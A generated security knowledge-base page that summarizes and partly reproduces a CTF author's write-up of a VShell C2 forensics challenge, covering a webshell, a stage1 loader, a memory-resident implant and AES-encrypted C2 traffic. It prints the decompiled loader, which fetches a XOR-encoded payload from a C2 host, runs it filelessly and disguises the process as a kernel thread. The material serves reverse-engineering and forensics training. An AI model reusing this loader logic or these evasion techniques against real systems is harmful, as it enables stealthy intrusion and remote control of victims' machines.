@@ -1,0 +1,317 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>V(N)shell 出题小记 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>V(N)shell 出题小记</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-02-02
+ · 作者：Yo1o · <a href="https://xz.aliyun.com/news/91550" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">CTF</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景
+本文为 VNCTF 2026 的出题记录与官方题解，基于真实 C2 框架 VShell 构建了一条完整的攻击链路模拟：PHP 一句话木马 → stage1 加载器 → stage2 主木马（VShell 客户端）→ 加密 C2 流量回传。出题思路大量参考了 Esonhugh 的《How-AI-Kills-the-VShell》研究。虽然以 CTF 形式呈现，但完整复现了红队 C2 上线、无文件载荷投递与加密通信的真实攻击技术，属于主机安全领域典型的攻击技术分析类内容。
+
+- 时间线（题目模拟的攻击链）
+1. 攻击者通过 8000 端口 Web 服务植入 PHP 一句话木马并执行系统命令；
+2. 混杂在垃圾文件中隐蔽传递 gift 文件（即 stage1 加载器）；
+3. 触发 bash open 脚本执行 stage1，木马成功上线；
+4. stage1 连接 C2 服务器（192.168.56.1:11451），下载经 0x99 异或加密的 stage2 主木马；
+5. stage2 在内存中解密并以 memfd 方式无文件执行，建立加密 C2 通道；
+6. 攻击者执行任意命令，并使用 zip 加密窃取文件（配合 zip2john 提取哈希作为考题）。
+
+- 攻击原理
+（1）Stage1 加载器（无文件攻击核心）：反编译显示其先检查 /tmp/log_de.log 标记文件避免重复执行，随后通过 socket 循环连接 C2，发送 &#34;l64&#34; 握手报文及监听地址信息；接收数据时逐字节异或 0x99 解密 stage2；随后调用 syscall 319（memfd_create）创建匿名内存文件描述符，将解密后的 stage2 写入 memfd（全程不落盘），最终通过 fexecve 从内存文件直接执行，并将 argv[0] 设置为 &#34;[kworker/0:2]&#34; 伪装成内核工作线程。
+（2）Stage2 配置加密：VShell 将 20480 字节（5000h）的加密 config 嵌入二进制，采用 AES-CBC 解密，key 与 IV 均复用配置块前 16 字节（实际为 0 填充而非 PKCS7），解密后为 JSON 结构（含 server、type、vkey、salt 等字段）。
+（3）C2 流量加密：采用 AES-GCM 模式，nonce 作为 IV，密钥为 salt 的 MD5 值；流量包格式为 4 字节分隔符（如 d7000000）+ 12 字节 nonce + 任意长度密文 + 16 字节垃圾数据。
+
+- 攻击详情
+- 初始访问：PHP webshell（shell.php）执行系统命令，HTTP 请求中可见命令执行痕迹；
+- 隐蔽投递：gift 加载器夹带在正常文件交互流量中传递，降低检测概率；
+- C2 通信：VShell TCP 模式监听 0.0.0.0:11451，通过 Vkey（We1c0nn3_t0_VNctf2O26!!!）认证，Salt（It_is_my_secret!!!）派生流量加密密钥；
+- 题解路径：通过 Wireshark 过滤 http.request.uri contains &#34;shell.php&#34; 定位攻击行为，导出 gift 与 open 脚本，IDA 逆向 stage1 提取 stage2，再通过 IDA 脚本提取 20480 字节配置块并 AES-CBC 解密（或直接在 pwndbg 中对 encoding_json_Unmarshal 调用处 0x598FB8 下断点读取明文 JSON），最后基于 AES-GCM 逻辑解密 C2 流量。
+
+- 攻击特征
+- 无文件执行：memfd_create + fexecve 组合使 stage2 全程驻留内存、不落盘，规避基于文件落地的检测；
+- 进程伪装：argv[0] 伪装为 &#34;[kworker/0:2]&#34; 内核线程名，属于典型的防御规避（Masquerading）手法；
+- 传输混淆：stage2 下载流量使用单字节 0x99 异或编码；
+- 配置保护：AES-CBC 加密的 20480 字节嵌入式配置块，key/IV 复用前 16 字节；
+- 流量加密：AES-GCM（key=MD5(salt)），报文尾部附加 16 字节垃圾数据干扰分析；
+- 执行标记：/tmp/log_de.log 作为执行标记防止重复运行。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:17:48</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">出题思路
+php一句话木马-&gt;stage1-&gt;stage2-&gt;zip2json
+环境准备
+VShell监听：
+mode:
+TCP
+Listen_addr:
+0.0.0.0:11451
+Vkey:
+We1c0nn3_t0_VNctf2O26!!!
+Salt:
+It_is_my_secret!!!
+Virtualbox Kali linux
+单网卡：Host-only:
+192.168.56.103
+桌面有个VIP_file，内容是
+Welcome to the V&amp;N family
+具体流程
+先访问8000,随便点几个，水水流量包，然后发送这个gift文件（得隐蔽点），再随便传递一些垃圾文件
+接着我触发sh文件运行stage1，成功上线，然后随便执行命令，用zip加密了一个文件，并用zip2john提取对应的pk哈希值，需要恢复内容（强网拟态决赛遇到的知识点，真感觉不错
+官方wp（我写的，所以官方
+tips:本次出题大部分借鉴
+GitHub - Esonhugh/How-AI-Kills-the-VShell: Article backup
+提取stage1,stage2
+初步打开流量包分析，看到shell.php执行了一些系统命令，过滤分析
+http.request.uri contains &#34;shell.php&#34;
+可以看到我传递了一些文件，最后执行了
+bash open
+先分析open文件
+http contains &#34;open&#34;
+追踪到这个open是一个sh脚本文件，作用是执行gift程序，已经可以猜测到了，这里的gift就是stage1加载器
+将gift导出，并用ida进行逆向分析
+对main函数进行反编译，了解加载器主要逻辑
+int __fastcall main(int argc, const char **argv, const char **envp)
+{
+  struct hostent *v3; // rax
+  in_addr_t v4; // eax
+  int v5; // eax
+  int v6; // ebx
+  int v7; // r12d
+  int v8; // edx
+  _BYTE *v9; // rax
+  __int64 v10; // rcx
+  _DWORD *v11; // rdi
+  _BYTE buf[2]; // [rsp+2h] [rbp-1476h] BYREF
+  int optval; // [rsp+4h] [rbp-1474h] BYREF
+  char *argva[2]; // [rsp+8h] [rbp-1470h] BYREF
+  sockaddr addr; // [rsp+1Ch] [rbp-145Ch] BYREF
+  char name[33]; // [rsp+2Fh] [rbp-1449h] BYREF
+  char resolved[1024]; // [rsp+50h] [rbp-1428h] BYREF
+  _BYTE v19[4136]; // [rsp+450h] [rbp-1028h] BYREF
+
+  if ( !access(&#34;/tmp/log_de.log&#34;, 0) )
+    exit(0);
+  qmemcpy(name, &#34;192.168.56.1&#34;, sizeof(name));
+  *(_QWORD *)&amp;addr.sa_family = 3140222978LL;
+  *(_QWORD *)&amp;addr.sa_data[6] = 0;
+  v3 = gethostbyname(name);
+  if ( v3 )
+    v4 = **(_DWORD **)v3-&gt;h_addr_list;
+  else
+    v4 = inet_addr(name);
+  *(_DWORD *)&amp;addr.sa_data[2] = v4;
+  v5 = socket(2, 1, 0);
+  v6 = v5;
+  if ( v5 &gt;= 0 )
+  {
+    optval = 10;
+    setsockopt(v5, 6, 7, &amp;optval, 4u);
+    while ( connect(v6, &amp;addr, 0x10u) == -1 )
+      sleep(0xAu);
+    send(v6, &#34;l64   &#34;, 6u, 0);
+    buf[0] = addr.sa_data[0];
+    buf[1] = addr.sa_data[1];
+    send(v6, buf, 2u, 0);
+    send(v6, name, 0x20u, 0);
+    v7 = syscall(319, &#34;a&#34;, 0);
+    if ( v7 &gt;= 0 )
+    {
+      while ( 1 )
+      {
+        v8 = recv(v6, v19, 0x1000u, 0);
+        if ( v8 &lt;= 0 )
+          break;
+        v9 = v19;
+        do
+          *v9++ ^= 0x99u;
+        while ( (int)((_DWORD)v9 - (unsigned int)v19) &lt; v8 );
+        write(v7, v19, v8);
+      }
+      v10 = 1024;
+      v11 = v19;
+      while ( v10 )
+      {
+        *v11++ = 0;
+        --v10;
+      }
+      close(v6);
+      realpath(*argv, resolved);
+      setenv(&#34;CWD&#34;, resolved, 1);
+      argva[0] = &#34;[kworker/0:2]&#34;;
+      argva[1] = 0;
+      fexecve(v7, argva, _bss_start);
+    }
+  }
+  return 0;
+}
+简而言之，就是加载器会连接远程服务器下载stage2主木马，在下载过程中，会对数据进行
+0x99
+异或
+先划拉到执行
+bash open
+那里，下面会看到受害机器与新的端口进行握手，然后就是传递stage2，其实已经可以锁定第二题答案了，就是
+192.168.56.1:11451
+对stage1仔细分析的话，会明白，加载器会先传递l64和监听地址等信息，然后接收异或数据
+提取出来stage2后继续逆向分析
+提取config
+方法一
+具体程序逻辑还是参照上面提供的github仓库链接，那位大佬描述的很清晰
+至于config如何提取，我有小技巧
+手撕两天GO汇编，re手还是太辛苦了
+在汇编里面直接搜索
+5000h
+就能找到加密
+config
+存放的位置（我观察了老久了，发现vshell的任何模式对于config的加密数据，最后都是生成5000h大小，也就是20480字节的空间存储
+观察到这个大小的字节
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
